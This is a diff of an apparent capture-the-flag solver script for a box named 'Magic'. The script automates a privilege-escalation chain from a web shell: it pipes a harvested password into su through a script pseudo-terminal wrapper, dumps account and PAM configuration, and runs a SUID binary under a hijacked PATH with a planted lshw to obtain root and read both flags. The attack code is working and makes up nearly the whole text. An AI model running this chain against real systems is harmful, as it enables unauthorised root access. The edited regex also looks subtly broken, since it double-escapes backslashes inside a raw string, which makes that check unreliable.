@@ -109,53 +109,31 @@ chmod 0755 /tmp/magic-path/lshw
 echo '[SUID sysinfo]'
 PATH=/tmp/magic-path:/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin /bin/sysinfo
 """
-remote_script = (
-    "import os, pty, select, sys, time\n"
-    + "inner = " + repr(inner) + "\n"
-    + "password = " + repr(user_password) + "\n"
-    + "pid, fd = pty.fork()\n"
-    + "if pid == 0:\n"
-    + "    os.execvp('su', ['su', '-s', '/bin/bash', '-c', inner, 'theseus'])\n"
-    + "buf = bytearray()\n"
-    + "sent = False\n"
-    + "status = None\n"
-    + "deadline = time.time() + 30\n"
-    + "while time.time() < deadline:\n"
-    + "    ready, _, _ = select.select([fd], [], [], 0.2)\n"
-    + "    if ready:\n"
-    + "        try: chunk = os.read(fd, 4096)\n"
-    + "        except OSError: chunk = b''\n"
-    + "        if chunk:\n"
-    + "            buf.extend(chunk)\n"
-    + "            if not sent and b'Password:' in buf:\n"
-    + "                os.write(fd, password.encode() + b'\\n')\n"
-    + "                sent = True\n"
-    + "    waited, status = os.waitpid(pid, os.WNOHANG)\n"
-    + "    if waited:\n"
-    + "        while True:\n"
-    + "            ready, _, _ = select.select([fd], [], [], 0.1)\n"
-    + "            if not ready: break\n"
-    + "            try: chunk = os.read(fd, 4096)\n"
-    + "            except OSError: break\n"
-    + "            if not chunk: break\n"
-    + "            buf.extend(chunk)\n"
-    + "        break\n"
-    + "if status is None:\n"
-    + "    os.kill(pid, 9)\n"
-    + "    _, status = os.waitpid(pid, 0)\n"
-    + "sys.stdout.buffer.write(buf)\n"
-    + "sys.exit(os.WEXITSTATUS(status) if os.WIFEXITED(status) else 128)\n"
+account_state = web_command(
+    "getent passwd theseus; passwd -S theseus; "
+    + "stat -c '%A %U:%G' /bin/su; "
+    + "grep -v '^[[:space:]]*#' /etc/pam.d/su"
 )
-privilege_output = web_command("python3 -c " + shlex.quote(remote_script))
+print("DEBUG account state: " + account_state)
+
+inner_command = "su -s /bin/bash -c " + shlex.quote(inner) + " theseus"
+pty_command = (
+    "printf '%s\\n' "
+    + shlex.quote(user_password)
+    + " | script -q -e -c "
+    + shlex.quote(inner_command)
+    + " /dev/null"
+)
+privilege_output = web_command(pty_command + " 2>&1")
 require(
-    re.search(r"uid=\d+\(theseus\)", privilege_output) is not None and EXPECTED_USER in privilege_output,
+    re.search(r"uid=\\d+\\(theseus\\)", privilege_output) is not None
+    and EXPECTED_USER in privilege_output,
     "su did not reach theseus or the User Flag was unreadable: " + privilege_output[-2000:],
 )
 require(
     "uid=0(root)" in privilege_output and EXPECTED_ROOT in privilege_output,
     "SUID PATH hijack did not execute as root or read the Root Flag: " + privilege_output[-2000:],
 )
-
-
 print("PASS: www-data -> theseus -> SUID PATH hijack -> root Flag")
+
 print("PASS: complete Magic external-player attack chain")
